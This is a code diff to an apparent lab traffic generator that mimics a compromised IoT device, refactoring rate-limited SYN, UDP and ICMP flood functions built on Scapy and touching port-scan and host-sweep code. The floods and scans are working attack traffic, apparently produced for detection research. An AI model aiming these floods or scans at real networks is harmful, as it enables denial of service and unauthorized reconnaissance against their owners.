@@ -65,8 +65,8 @@ BENIGN_AFTER_S = float(os.environ.get("BENIGN_AFTER_S", "20"))
 BENIGN_PERIOD_S = float(os.environ.get("BENIGN_PERIOD_S", "2.0"))
 BENIGN_MIX = os.environ.get("BENIGN_MIX", "0") == "1"
 BENIGN_AUTH_EVERY = int(os.environ.get("BENIGN_AUTH_EVERY", "25"))
-COAP_PEER = os.environ.get("COAP_PEER", "10.10.2.32")       # upstream services: an iot_lan peer would not cross the gateway
-MODBUS_PEER = os.environ.get("MODBUS_PEER", "10.10.2.22")
+COAP_PEER = os.environ.get("COAP_PEER") or BROKER_HOST.rsplit(".", 1)[0] + ".32"       # upstream services: an iot_lan peer would not cross the gateway
+MODBUS_PEER = os.environ.get("MODBUS_PEER") or BROKER_HOST.rsplit(".", 1)[0] + ".22"
 SPORTS = tuple(int(p) for p in (os.environ.get("ATTACK_SPORTS") or "1024-65535").split("-"))
 SCAN_BIND = bool(os.environ.get("ATTACK_SPORTS"))           # connect() scans pick a kernel port unless a range is set
 ICMP_RANDOM_ID = os.environ.get("ICMP_RANDOM_ID", "0") == "1"  # pre-phase-3 behaviour: a new echo id per packet
@@ -80,24 +80,51 @@ def log(event, **kw):
     print(json.dumps({"ts": time.time(), "device_id": DEVICE_ID, "event": event, **kw}) + "\n", end="", flush=True)  # one write per line: two threads (paho) or processes must not interleave events
 
 
-def syn_flood():
-    """Rate-limited SYN flood using Scapy L3 sends. Bounded by rate and duration."""
-    from scapy.all import IP, TCP, send  # imported here so scan_port needs no scapy
+MAX_LAG = 2  # intervals a late sender may catch up back to back; older backlog is dropped
+
+
+def paced_loop(interval, duration, send_one, clock=time.monotonic, sleep=time.sleep):
+    """Call send_one(n) against absolute deadlines (start + n * interval) until start + duration, so the
+    time a send takes is not added to the period. Returns (sent, elapsed_s)."""
+    start = due = clock()
+    end = start + duration
+    sent = 0
+    while max(due, clock()) < end - 1e-9:
+        send_one(sent)
+        sent += 1
+        due = max(due + interval, clock() - MAX_LAG * interval)
+        sleep(max(0.0, min(due, end) - clock()))
+    return sent, clock() - start
+
+
+def send_flood(build, begin):
+    """Run one flood over a single reused L3 socket (scapy send() opens and closes one per packet,
+    about 27 ms). Same socket class as send(), so the frames differ only in timing."""
+    from scapy.all import conf
 
     pps = min(RATE_PPS, MAX_PPS)
-    interval = 1.0 / pps
-    deadline = time.time() + DURATION_S
-    sent = 0
-    log("flood_begin", target=TARGET_IP, port=TARGET_PORT, rate_pps=pps, duration_s=DURATION_S)
-    while time.time() < deadline:
-        pkt = IP(dst=TARGET_IP) / TCP(sport=rng.randint(*SPORTS), dport=TARGET_PORT,
-                                      flags="S", seq=rng.randint(0, 2**32 - 1))
-        send(pkt, verbose=0)
-        sent += 1
-        if sent % 100 == 0:
-            log("flood_progress", sent=sent)
-        time.sleep(interval)
-    log("flood_end", sent=sent)
+    sock = conf.L3socket()
+    log("flood_begin", **begin, rate_pps=pps, duration_s=DURATION_S)
+
+    def one(n):
+        sock.send(build(n))
+        if (n + 1) % 100 == 0:
+            log("flood_progress", sent=n + 1)
+
+    try:
+        sent, elapsed = paced_loop(paced(RATE_PPS), DURATION_S, one)
+    finally:
+        sock.close()
+    log("flood_end", sent=sent, requested_pps=pps, achieved_pps=round(sent / elapsed, 3), elapsed_s=round(elapsed, 3))
+
+
+def syn_flood():
+    """Rate-limited SYN flood. Bounded by rate and duration."""
+    from scapy.all import IP, TCP  # imported here so scan_port needs no scapy
+
+    send_flood(lambda n: IP(dst=TARGET_IP) / TCP(sport=rng.randint(*SPORTS), dport=TARGET_PORT,
+                                                flags="S", seq=rng.randint(0, 2**32 - 1)),
+               {"target": TARGET_IP, "port": TARGET_PORT})
 
 
 def port_scan():
@@ -132,25 +159,17 @@ def paced(pps):
 
 
 def flood(kind):
-    """Shared bounded loop for the packet floods: build one packet, send, sleep, until the deadline."""
-    from scapy.all import ICMP, IP, UDP, Raw, send
+    """UDP and ICMP floods: one packet per deadline."""
+    from scapy.all import ICMP, IP, UDP, Raw
 
-    interval = paced(RATE_PPS)
-    deadline = time.time() + DURATION_S
-    sent = 0
     echo_id = rng.randint(0, 65535)  # one id per flood, seq increments, as common ping tools do
-    log("flood_begin", kind=kind, target=TARGET_IP, port=TARGET_PORT, rate_pps=min(RATE_PPS, MAX_PPS), duration_s=DURATION_S)
-    while time.time() < deadline:
+
+    def build(n):
         if kind == "udp":
-            pkt = IP(dst=TARGET_IP) / UDP(sport=rng.randint(*SPORTS), dport=TARGET_PORT) / Raw(rng.randbytes(64))
-        else:
-            pkt = IP(dst=TARGET_IP) / ICMP(id=rng.randint(0, 65535) if ICMP_RANDOM_ID else echo_id, seq=sent & 0xFFFF) / Raw(rng.randbytes(56))
-        send(pkt, verbose=0)
-        sent += 1
-        if sent % 100 == 0:
-            log("flood_progress", sent=sent)
-        time.sleep(interval)
-    log("flood_end", sent=sent)
+            return IP(dst=TARGET_IP) / UDP(sport=rng.randint(*SPORTS), dport=TARGET_PORT) / Raw(rng.randbytes(64))
+        return IP(dst=TARGET_IP) / ICMP(id=rng.randint(0, 65535) if ICMP_RANDOM_ID else echo_id, seq=n & 0xFFFF) / Raw(rng.randbytes(56))
+
+    send_flood(build, {"kind": kind, "target": TARGET_IP, "port": TARGET_PORT})
 
 
 def host_sweep():
@@ -160,7 +179,7 @@ def host_sweep():
     from scapy.all import ARP, ICMP, IP, Ether, send, sendp
 
     own = os.environ.get("OWN_IP", "10.10.1.66")
-    lan = ip_network(os.environ.get("OWN_NET", "10.10.1.0/24"))
+    lan = ip_network(os.environ.get("OWN_NET") or own + "/24", strict=False)
     targets = [str(h) for c in SWEEP_CIDRS.split(",") for h in (ip_network(c, strict=False).hosts()) if str(h) != own]
     interval = paced(RATE_PPS)
     deadline = time.time() + DURATION_S
